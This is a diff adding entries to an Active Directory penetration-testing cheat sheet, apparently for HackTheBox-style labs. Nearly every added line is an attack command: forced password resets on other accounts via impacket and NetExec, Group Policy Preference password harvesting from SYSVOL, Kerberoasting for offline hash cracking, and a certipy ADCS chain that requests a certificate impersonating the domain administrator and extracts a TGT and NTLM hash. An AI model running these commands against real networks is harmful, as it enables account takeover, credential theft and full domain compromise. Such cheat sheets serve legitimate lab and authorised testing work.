@@ -709,6 +709,19 @@ impacket-GetNPUsers -dc-ip $IP -request 'htb.local/' -no-pass
 sudo ntpdate $IP
 impacket-GetUserSPNs -request -dc-ip $IP dc.htb/SVC_TGS:$password[cpassword]
 
+# Impacket-Changepasswd
+# Reset (admin/ForceChangePassword, doesn't need current password)
+impacket-changepasswd 'domain.local/newuser@IP' -newpass 'Password123!' -altuser 'domain.local/olduser' -altpass 'oldpass' -reset
+
+# Self-change (you know current password)
+impacket-changepasswd 'domain.local/USER@IP' -newpass 'Password123!' -protocol smb-samr   
+
+# For STATUS_PASSWORD_MUST_CHANGE accounts
+smbpasswd -r $IP -U 'domain.local/user'   
+
+# Samba-tool onl if samba is joined to the domain
+samba-tool user setpassword newuser --newpassword='Password123!' -U 'domain.local/olduser%'oldpass'   
+
 ## WinRM [only when we have creds and Webserver Microsoft HTTPAPI]
 evil-winrm -i $IP -u $USERNAME -p 'pass'
 
@@ -964,7 +977,7 @@ GetUserSPNs.py "$DOMAIN/$USER:$PASS" -dc-ip "$DC"
 
 # Request TGS tickets for identified SPN accounts
 # Output is formatted for offline password-strength auditing
-GetUserSPNs.py "$DOMAIN/$USER:$PASS" -dc-ip "$DC" -request
+GetUserSPNs.py "$DOMAIN/$USER:$PASS" -dc-host DC01.domain.local -dc-ip "$DC" -request
 
 # Save requested TGS material to a file
 GetUserSPNs.py "$DOMAIN/$USER:$PASS" -dc-ip "$DC" -request -outputfile spn_hashes.txt
@@ -1102,6 +1115,30 @@ nxc smb "$DC" -u "$USER" -p "$PASS" --get-sid
 # Enumerate computers through SMB
 nxc smb "$DC" -u "$USER" -p "$PASS" --computers
 
+# To grab GPP passwords from Linux, use nxc SMB to spider SYSVOL:
+nxc smb '$DC' -u '$USER' -p '$PASS' --spider   
+
+# Or read the GPP XML directly:
+nxc smb '$DC' -u '$USER' -p '$PASS' -M gpp
+
+# Generate host file
+nxc smb '$DC' -u '$USER' -p '$PASS' --generate-hosts-file
+
+# Continue on success
+
+nxc smb '$DC' -u '$USER' -p '$PASS' --continue-on-success
+
+# Use modules 
+nxc smb '$DC' -u '$USER' -p '$PASS' -L # --options , -M , -o
+
+# Change password of a DIFFERENT user (requires ForceChangePassword or admin)
+nxc smb '$DC' -u '$USER' -p '$PASS' -M change-password -o USER=theusertochangepasswd NEWPASS='Password123!'
+
+# Change my OWN password (e.g. STATUS_PASSWORD_MUST_CHANGE)
+nxc smb '$DC' -u '$USER' -p '$PASS' -M change-password -o NEWPASS='Password123!'
+
+# Set NT hash instead of plaintext
+nxc smb '$DC' -u '$USER' -p '$PASS' -M change-password -o USER=theusertochangepasswd NEWNTHASH=hashvalue   
 
 # -------------------- LDAP --------------------
 
@@ -1543,6 +1580,7 @@ python3 targetedKerberoast.py -h
 #   Do not run modification or ticket-request operations
 #   against production accounts without explicit approval.
 
+targetedkerberoast.py -d domain.local -u '$USER' -p '$PASS'
 
 # ============================================================
 # LDAPSEARCH
@@ -2022,6 +2060,15 @@ certipy-ad find \
 -u "$USER@$DOMAIN" -p "$PASS" \
 -dc-ip "$DC" -oids
 
+# 1. Request the spoofed cert (your command)
+certipy-ad req -u '$USER' -p '$PASS' -dc-ip '$IP' -target 'dc01.domain.local' -ca 'domain-DC01-CA' -template 'CA_Vuln_Template_Name' -upn 'administrator@domain.local' -sid 'sid-value'
+
+# 2. Authenticate with the cert → get TGT + NTLM hash
+certipy-ad auth -pfx administrator.pfx -dc-ip '$IP'
+
+# 3. Use the TGT (exported to KRB5CC_ADMIN) or the NTLM hash for further ops
+export KRB5CCNAME=KRB5CC_ADMIN
+nxc smb '$DC' -u 'administrator' -k   $ OR certipy-ad auth -pfx 'file.pfx' -dc-ip '$IP'
 
 # -------------------- CERTIFICATE AUTHORITY --------------------
 
